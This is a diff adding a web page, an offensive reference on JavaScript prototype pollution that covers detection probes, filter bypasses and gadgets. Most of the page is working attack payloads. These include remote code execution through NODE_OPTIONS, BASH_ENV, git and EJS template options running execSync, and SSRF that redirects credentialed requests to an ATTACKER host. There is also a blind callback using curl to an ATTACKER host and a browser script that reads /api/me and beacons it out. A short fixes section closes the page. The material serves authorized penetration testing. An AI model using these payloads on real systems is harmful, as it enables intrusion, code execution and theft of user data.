@@ -1,0 +1,344 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Prototype pollution — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Prototype<span>Pollution</span></div>
+  <span class="tag">Prototype pollution reference · the property nobody set</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Prototype pollution — Reference</h1>
+    <div class="sub">Every object inherits from one object. Whoever writes on it gives all the others a role, an option or a variable they never had</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing JavaScript applications, on the server and in the browser, for <strong>prototype pollution</strong>. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Find the way in: code that copies my keys into an object of its own (merge, extend, set by path, brackets in a form or a query).</span><span class="ln">2. Prove it without breaking anything: a status code, the indentation of a JSON answer, a key that comes back alone.</span><span class="ln">3. One object or all of them? A plain copy changes one object. A deep merge changes Object.prototype.</span><span class="ln">4. A word is filtered: constructor and prototype, a list inside a list, another format.</span><span class="ln">5. Find the gadget: a line that reads a property nobody set. A role, an option, a path, a URL, a variable.</span><span class="ln">6. Use it: access, files, the server's own requests, code execution.</span><span class="ln">7. Put it back. What I set is in every object of the process until it restarts, for every user.</span><span class="ln">8. In the browser it is the same two halves: the address is the way in, a script or an HTML sink is the gadget.</span></code></pre>
+<h1 id="how">How it works</h1>
+<pre><code><span class="ln">const mine = {};</span><span class="ln">mine.__proto__ === Object.prototype             // true: every plain object inherits from it</span><span class="ln">merge(mine, JSON.parse('{"__proto__":{"isAdmin":true}}'));</span><span class="ln">({}).isAdmin                                    // true, in an object that was just made</span></code></pre>
+<table>
+<thead><tr><th>It takes</th><th>Where it is</th></tr></thead>
+<tbody>
+<tr><td>A <strong>way in</strong>: code that copies my keys into its object</td><td>Saving a profile, settings, a cart, an import, a <code>PATCH</code>. In the browser, <code>?a[b]=c</code> or what follows the <code>#</code></td></tr>
+<tr><td>A <strong>gadget</strong>: code that reads a property nobody set</td><td><code>if (user.isAdmin)</code>, the options of a template engine, of a child process, of an HTTP client</td></tr>
+</tbody>
+</table>
+<p>Only what has no value of its own changes. If the user already has <code>role: "user"</code>, an inherited <code>role</code> is never looked at: pick a property the object does not have.</p>
+<h1 id="detect">Is it there?</h1>
+<p>Start with probes that harm nobody, and take them back afterwards.</p>
+<pre><code><span class="ln"><span class="c-cmt"># 1. a status code. Broken JSON was answered with 400 before. And now?</span></span><span class="ln">{"__proto__":{"status":418}}        then send:  {"a":</span><span class="ln"><span class="c-cmt"># 2. the indentation of every JSON answer</span></span><span class="ln">{"__proto__":{"json spaces":9}}</span><span class="ln"><span class="c-cmt"># 3. a key of mine that later comes back alone, at the top of an answer</span></span><span class="ln">{"__proto__":{"zqx":"1"}}</span><span class="ln"><span class="c-cmt"># take them back: there is no delete, only a value that does nothing</span></span><span class="ln">{"__proto__":{"status":0,"json spaces":""}}</span></code></pre>
+<table>
+<thead><tr><th>The answer</th><th>Meaning</th></tr></thead>
+<tbody>
+<tr><td>The status of an error changed, or JSON is suddenly indented</td><td>Polluted</td></tr>
+<tr><td><code>"zqx":"1"</code> at the top of an answer, with no <code>__proto__</code> around it</td><td>Polluted: a later copy picked the inherited key up</td></tr>
+<tr><td><code>"__proto__":{…}</code> comes back as it went</td><td>Not polluted: it was stored as an ordinary key</td></tr>
+<tr><td><code>Maximum call stack size exceeded</code></td><td>Polluted, with an object: every object has it now, itself included, and a <code>for…in</code> merge never ends. Send text values, or restart</td></tr>
+<tr><td>An error naming the key (<code>forbidden prototype property</code>)</td><td>The framework or a filter saw the word: try the other forms</td></tr>
+<tr><td>Everything answers 500 since the probe</td><td>Something the whole application reads was overwritten. Put it back</td></tr>
+</tbody>
+</table>
+<p>When the first form does nothing, try the others before giving up: <code>constructor.prototype</code>, a path (<code>__proto__.x</code>), brackets in a form, every route that saves something (<code>PUT</code>, <code>PATCH</code>, settings, cart, import).</p>
+<h1 id="one">One object, not all of them</h1>
+<p>A copy that does not go into objects cannot reach <code>Object.prototype</code>. It can still give <strong>one</strong> object a new prototype, and that is enough when the check is on that object.</p>
+<pre><code><span class="ln">for (const field in body) { if (!FORBIDDEN.includes(field)) user[field] = body[field]; }</span><span class="ln">Object.assign(user, body);</span></code></pre>
+<pre><code><span class="ln">{"email":"a@b.example","__proto__":{"isAdmin":true}}</span></code></pre>
+<p><code>JSON.parse</code> makes <code>__proto__</code> an ordinary key of the body. Assigning it to <code>user</code> is not an ordinary assignment: it replaces the prototype of <code>user</code>. A filter that deletes <code>isAdmin</code> from the body sees nothing, because the key is one level down.</p>
+<table>
+<thead><tr><th>The copy</th><th>What <code>{"__proto__":{"x":1}}</code> does</th></tr></thead>
+<tbody>
+<tr><td><code>Object.assign(a, b)</code>, <code>a[k] = b[k]</code> in a loop</td><td><code>a.x</code> is 1. Nobody else's</td></tr>
+<tr><td>A deep merge with <code>for…in</code></td><td>Every object's <code>x</code> is 1</td></tr>
+<tr><td><code>{...a, ...b}</code>, <code>structuredClone(b)</code></td><td>Nothing: the copy has an ordinary key called <code>__proto__</code></td></tr>
+</tbody>
+</table>
+<h1 id="merge">The deep merge</h1>
+<pre><code><span class="ln">function merge(target, source) {</span><span class="ln">  for (const key in source) {</span><span class="ln">    if (typeof source[key] === 'object' &amp;&amp; source[key] !== null) {</span><span class="ln">      if (typeof target[key] !== 'object' || target[key] === null) target[key] = {};</span><span class="ln">      merge(target[key], source[key]);          // target["__proto__"] is Object.prototype</span><span class="ln">    } else {</span><span class="ln">      target[key] = source[key];</span><span class="ln">    }</span><span class="ln">  }</span><span class="ln">}</span></code></pre>
+<pre><code><span class="ln">{"__proto__":{"isAdmin":true}}</span><span class="ln">{"profile":{"__proto__":{"isAdmin":true}}}      // when only the first level is inspected</span><span class="ln">{"__proto__":{"isAdmin":true,"admin":true,"role":"admin","verified":true}}</span></code></pre>
+<ul>
+<li>The name of the property comes from the code, a profile endpoint or the page's JavaScript.</li>
+<li>The value has to pass the comparison: <code>true</code>, <code>"true"</code>, <code>1</code>, <code>"admin"</code>.</li>
+<li>A role kept in the session is read when signing in: pollute, sign out, sign in again.</li>
+<li>It works for everybody at once. Do what is needed and put it back.</li>
+</ul>
+<p>Hand-written merges, <code>extend</code>, <code>defaultsDeep</code> and friends fall to this. Old versions of the well-known libraries too: <code>lodash.merge</code> before 4.17.11, <code>lodash.defaultsDeep</code> before 4.17.12, jQuery's <code>$.extend(true, …)</code> before 3.4.0.</p>
+<h1 id="lookup">My value as the name of a key</h1>
+<p>No copy at all. The application keeps things in a plain object and looks one up with a value of mine: <code>users[name]</code>, <code>keys[apiKey]</code>, <code>cart[id]</code>. Every object answers to a few names.</p>
+<pre><code><span class="ln">__proto__      constructor      toString      valueOf      hasOwnProperty</span></code></pre>
+<pre><code><span class="ln"><span class="c-cmt">// a key that "exists"</span></span><span class="ln">GET /api/export?key=__proto__</span><span class="ln">X-API-Key: constructor</span><span class="ln"><span class="c-cmt">// a user that "exists". With no password sent, undefined is compared with undefined</span></span><span class="ln">{"username":"constructor"}</span><span class="ln"><span class="c-cmt">// two values of mine in a row write on the prototype with no merge anywhere</span></span><span class="ln">store[user][id] = value        -&gt;   {"user":"__proto__","id":"isAdmin","value":true}</span></code></pre>
+<h1 id="filtered">When the word is filtered</h1>
+<table>
+<thead><tr><th>Form</th><th>When</th></tr></thead>
+<tbody>
+<tr><td><code>{"constructor":{"prototype":{"x":1}}}</code></td><td><code>__proto__</code> is skipped, deleted or refused. The one that works most often</td></tr>
+<tr><td><code>{"\u005f_proto__":{"x":1}}</code></td><td>Something in front matches the text of the body. JSON decodes it afterwards</td></tr>
+<tr><td><code>{"__pro__proto__to__":{"x":1}}</code></td><td>The filter removes the word once</td></tr>
+<tr><td><code>{"profile":{"__proto__":{"x":1}}}</code></td><td>Only the first level is looked at</td></tr>
+<tr><td><code>[["__proto__"],"x"]</code> instead of <code>"__proto__.x"</code></td><td>A path whose steps are compared with strings: a list is not a string, and names the same key</td></tr>
+<tr><td>A form, <code>multipart</code>, the query, a cookie</td><td>The filter only reads JSON</td></tr>
+</tbody>
+</table>
+<p>Which hand-written merge falls to what:</p>
+<table>
+<thead><tr><th>The merge</th><th>Falls to</th></tr></thead>
+<tbody>
+<tr><td>Goes in whenever the source value is an object</td><td><code>__proto__</code> and <code>constructor.prototype</code></td></tr>
+<tr><td>Goes in only when the target value is an object too</td><td><code>__proto__</code> only: <code>constructor</code> is a function</td></tr>
+<tr><td>Skips the key <code>__proto__</code></td><td><code>constructor.prototype</code>, if it goes into what is merely defined</td></tr>
+</tbody>
+</table>
+<h1 id="paths">Ways in that are not a merge</h1>
+<pre><code><span class="ln"><span class="c-cmt">// a setter by path: set(obj, "a.b.c", value)</span></span><span class="ln">{"key":"__proto__.x","value":"1"}</span><span class="ln">{"key":"constructor.prototype.x","value":"1"}</span><span class="ln">{"key":["__proto__","x"],"value":"1"}</span><span class="ln">{"key":[["__proto__"],"x"],"value":"1"}</span><span class="ln"><span class="c-cmt">// brackets, in a form or in the query</span></span><span class="ln">prefs[__proto__][x]=1</span><span class="ln">constructor[prototype][x]=1</span><span class="ln"><span class="c-cmt">// keys with dots that are unfolded, JSON pointers, JSON Patch, an .ini section</span></span><span class="ln">{"__proto__.x":"1"}</span><span class="ln">{"path":"/__proto__/x","value":"1"}</span><span class="ln">[{"op":"add","path":"/constructor/prototype/x","value":"1"}]</span><span class="ln">[__proto__]</span></code></pre>
+<p>A path setter writes one value at a time, and usually only text. That is enough for most gadgets: a role, a file name, a URL, an environment variable, a line of code.</p>
+<h1 id="files">Gadget: an option that names a file</h1>
+<pre><code><span class="ln">const partial = layout.partial || 'footer.html';</span><span class="ln">res.sendFile(name, options);                     // root, dotfiles, extensions</span></code></pre>
+<pre><code><span class="ln">{"__proto__":{"partial":"../../../etc/passwd"}}</span><span class="ln"><span class="c-cmt">// static files: dotfiles (.env, .git/config), and backups without knowing the extension</span></span><span class="ln">{"__proto__":{"dotfiles":"allow"}}</span><span class="ln">{"__proto__":{"extensions":"bak"}}</span></code></pre>
+<p>One request, no risk, and it is often where a password is. Look for options called <code>root</code>, <code>views</code>, <code>layout</code>, <code>partial</code>, <code>filename</code>, <code>template</code>, <code>extensions</code>.</p>
+<h1 id="requests">Gadget: the server's own requests</h1>
+<p>When the application calls another service, the options of that call are a gadget: where it goes, through what, with which headers. Its request arrives with its credentials.</p>
+<pre><code><span class="ln">const base = options.baseUrl || DEFAULT;         // empty options, so the inherited one</span><span class="ln">fetch(base + '/collect', { headers: { authorization: 'Bearer ' + TOKEN } });</span></code></pre>
+<pre><code><span class="ln">{"__proto__":{"baseUrl":"http://ATTACKER:8000"}}</span></code></pre>
+<table>
+<thead><tr><th>The application calls with</th><th>Property</th></tr></thead>
+<tbody>
+<tr><td>Code of its own</td><td>Whatever it reads: <code>baseUrl</code>, <code>host</code>, <code>endpoint</code>, <code>callback</code></td></tr>
+<tr><td><code>axios</code></td><td><code>proxy: {host, port, protocol}</code>, <code>baseURL</code></td></tr>
+<tr><td><code>http.request({host: …})</code></td><td><code>hostname</code></td></tr>
+<tr><td><code>fetch</code></td><td><code>headers</code>, <code>method</code>, <code>body</code> are added to the call</td></tr>
+<tr><td><code>curl</code>, <code>wget</code> or Python started by the application</td><td><code>http_proxy</code> as a variable (next section)</td></tr>
+</tbody>
+</table>
+<p>Listen with <code>nc -lvnp 8000</code>, <code>python3 -m http.server 8000</code> or anything that logs headers.</p>
+<h1 id="child">Gadget: the application starts another program</h1>
+<p>Node copies every variable it finds in the environment object of a child process, inherited ones included. So a property on the prototype is a variable of the next program.</p>
+<pre><code><span class="ln"><span class="c-cmt">// the child is another node: NODE_OPTIONS loads a module before the program</span></span><span class="ln">JS="import{execSync}from'child_process';console.log(execSync('id').toString())"</span><span class="ln">{"__proto__":{"NODE_OPTIONS":"--import=data:text/javascript;base64,&lt;base64 of JS&gt;"}}</span><span class="ln"><span class="c-cmt">// older Node (before 18.18) has no --import</span></span><span class="ln">{"__proto__":{"NODE_OPTIONS":"--experimental-loader=data:text/javascript;base64,&lt;base64 of JS&gt;"}}</span></code></pre>
+<table>
+<thead><tr><th>The child is</th><th>Variable</th></tr></thead>
+<tbody>
+<tr><td><code>node</code></td><td><code>NODE_OPTIONS</code>, as above</td></tr>
+<tr><td>A bash script</td><td><code>BASH_ENV</code>: <code>$(BASH_ENV= bash -c 'id &gt; /tmp/x')</code>. Keep the empty <code>BASH_ENV=</code> inside, or it starts itself for ever</td></tr>
+<tr><td><code>git</code></td><td><code>GIT_CONFIG_COUNT=1</code>, <code>GIT_CONFIG_KEY_0=core.fsmonitor</code>, <code>GIT_CONFIG_VALUE_0=&lt;command&gt;</code></td></tr>
+<tr><td>Python</td><td><code>PYTHONWARNINGS=all:0:antigravity.x:0:0</code> with <code>BROWSER=&lt;command&gt; #%s</code></td></tr>
+<tr><td>Perl</td><td><code>PERL5OPT=-Mbase;print(</code>…<code>)</code></td></tr>
+<tr><td>Anything, if I can upload a file</td><td><code>LD_PRELOAD=/path/to/uploaded.so</code></td></tr>
+</tbody>
+</table>
+<ul>
+<li>A variable the process really has wins over an inherited one. If the service was started with</li>
+</ul>
+<p><code>NODE_OPTIONS</code> of its own, this one is not read.</p>
+<ul>
+<li>Recent Node only passes inherited variables on when the application gives the child an</li>
+</ul>
+<p>environment of its own (<code>{env: {...process.env, X: 1}}</code>). That is very common.</p>
+<ul>
+<li>Every later child obeys the variable too. Put it back as soon as it has worked.</li>
+<li>Buttons that start programs: reports, exports to PDF, backups, conversions, <code>git pull</code>.</li>
+</ul>
+<h1 id="template">Gadget: the template engine</h1>
+<p>A template engine builds a JavaScript function from the template and from its options. An option that ends up inside that function is code.</p>
+<pre><code><span class="ln"><span class="c-cmt">// EJS up to 3.1.6</span></span><span class="ln">{"__proto__":{"outputFunctionName":"x;return process.mainModule.require('child_process').execSync('id').toString();x"}}</span><span class="ln"><span class="c-cmt">// EJS up to 3.1.9</span></span><span class="ln">{"__proto__":{"client":1,"escapeFunction":"1;return process.mainModule.require('child_process').execSync('id').toString()"}}</span><span class="ln"><span class="c-cmt">// EJS behind Express 4: the options travel inside "view options"</span></span><span class="ln">{"__proto__":{"view options":{"client":1,"escapeFunction":"1;return process.mainModule.require('child_process').execSync('id').toString()"}}}</span></code></pre>
+<p>Then open any page that is rendered from a template.</p>
+<table>
+<thead><tr><th>It says</th><th>Meaning</th></tr></thead>
+<tbody>
+<tr><td><code>outputFunctionName is not a valid JS identifier</code></td><td>Polluted, and EJS is 3.1.7 or later: use <code>escapeFunction</code></td></tr>
+<tr><td><code>Cannot read properties of undefined (reading 'require')</code></td><td>The application uses ES modules: <code>process.getBuiltinModule('child_process')</code> on Node 20.16 and 22.3 or later</td></tr>
+<tr><td>The page looks as always</td><td>The compiled template is cached. Open one nobody has opened: a 404, a reset form</td></tr>
+<tr><td>Every page now shows the output of <code>id</code></td><td>It does, for everybody. Put it back and use a command that sends the output to you</td></tr>
+</tbody>
+</table>
+<p>Blind: make it wait (<code>sleep 5</code>) and time the answer, make it call you (<code>curl http://ATTACKER/$(whoami)</code>), or write the output where the web server serves files.</p>
+<p>Other engines have their own: Pug reads <code>block</code> and <code>code</code> nodes, Handlebars accepts a whole syntax tree (<code>type: "Program"</code>), <code>lodash.template</code> reads <code>sourceURL</code>.</p>
+<h1 id="browser">In the browser: the way in</h1>
+<p>Open the page with each form and type <code>Object.prototype.zqx</code> in the console.</p>
+<pre><code><span class="ln">/?__proto__[zqx]=1</span><span class="ln">/?__proto__.zqx=1</span><span class="ln">/?constructor[prototype][zqx]=1</span><span class="ln">/#__proto__[zqx]=1</span><span class="ln">/#constructor[prototype][zqx]=1</span></code></pre>
+<p>Query-string libraries that build nested objects (<code>deparam</code>, old <code>jquery-bbq</code>, hand-written parsers) are the usual way in. <code>URLSearchParams</code> is not one. JSON from the fragment, <code>localStorage</code> or a <code>postMessage</code>, merged with a deep <code>extend</code>, is another.</p>
+<p>Then the gadget: something a script reads and nobody sets.</p>
+<table>
+<thead><tr><th>The page does</th><th>Address</th></tr></thead>
+<tbody>
+<tr><td><code>script.src = config.url</code></td><td><code>/?__proto__[url]=data:text/javascript,alert(1)</code> or a script on my server</td></tr>
+<tr><td><code>el.innerHTML = options.title</code></td><td><code>/?__proto__[title]=&lt;img src%3Dx onerror%3Dalert(1)&gt;</code></td></tr>
+<tr><td><code>eval</code>, <code>setTimeout</code> or <code>new Function</code> with an option</td><td><code>/?__proto__[code]=alert(1)</code></td></tr>
+<tr><td><code>fetch(url, options)</code> and shows what comes back</td><td><code>/?__proto__[headers][x-user]=&lt;img src%3Dx onerror%3Dalert(1)&gt;</code></td></tr>
+</tbody>
+</table>
+<p>An <code>=</code> that belongs to the value goes as <code>%3D</code>, or the parser cuts there.</p>
+<pre><code><span class="ln"><span class="c-cmt">// find who reads a property: stop at the first script, paste, continue. The trace is the gadget</span></span><span class="ln">Object.defineProperty(Object.prototype, 'url', { configurable: true, get() { console.trace('read here'); return 'zqx'; } })</span></code></pre>
+<p>It is a link, so somebody has to open it. From a page of mine:</p>
+<pre><code><span class="ln">&lt;script&gt;location = 'http://TARGET/?__proto__[url]=data:text/javascript,' + encodeURIComponent("fetch('/api/me').then(r=&gt;r.text()).then(t=&gt;navigator.sendBeacon('http://ATTACKER/x',t))")&lt;/script&gt;</span></code></pre>
+<p>The script runs on the target's origin with the victim's session: it can read what the victim can read, <code>HttpOnly</code> cookie or not.</p>
+<h1 id="sanitizer">In the browser: a sanitizer with plain lists</h1>
+<pre><code><span class="ln">var ATTRIBUTES = { href: true, src: true, alt: true };</span><span class="ln">if (!ATTRIBUTES[attribute.name]) element.removeAttribute(attribute.name);</span></code></pre>
+<p>The list is a plain object, so it inherits. After <code>#constructor[prototype][onerror]=1</code> every object answers to <code>onerror</code>, the list included, and <code>&lt;img src=x onerror=…&gt;</code> comes through the cleaner untouched. The same goes for lists of tags, of URL schemes, of CSS properties.</p>
+<h1 id="fixes">Fixes</h1>
+<pre><code><span class="ln"><span class="c-cmt">// lookups by a value of the user: no prototype behind them</span></span><span class="ln">const table = Object.create(null);      const table = new Map();</span><span class="ln">if (Object.hasOwn(table, key)) { … }</span><span class="ln"><span class="c-cmt">// copying: refuse the three names at every depth, after checking that each step is a string</span></span><span class="ln">if (key === '__proto__' || key === 'constructor' || key === 'prototype') continue;</span><span class="ln"><span class="c-cmt">// options: read your own, not the inherited ones</span></span><span class="ln">const partial = Object.hasOwn(layout, 'partial') ? layout.partial : 'footer.html';</span><span class="ln"><span class="c-cmt">// a child process: an environment built from scratch</span></span><span class="ln">execFile(program, args, { env: Object.assign(Object.create(null), { PATH: process.env.PATH, BATCH: batch }) });</span></code></pre>
+<ul>
+<li>Validate the body against a schema and drop unknown keys, instead of merging what arrives.</li>
+<li>Keep libraries current: merges, path setters, template engines.</li>
+<li><code>node --disable-proto=delete</code> removes the <code>__proto__</code> accessor: the <code>__proto__</code> forms stop</li>
+</ul>
+<p>working and <code>constructor.prototype</code> does not. <code>Object.freeze(Object.prototype)</code> stops every write to it, and leaves the single-object case and the lookups by name. Both are nets under the fixes above, not instead of them.</p>
+<ul>
+<li>In the browser: <code>Object.create(null)</code> or <code>Set</code> for allow-lists, <code>URLSearchParams</code> for the</li>
+</ul>
+<p>address, and a real sanitizer (DOMPurify) instead of a hand-written one.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
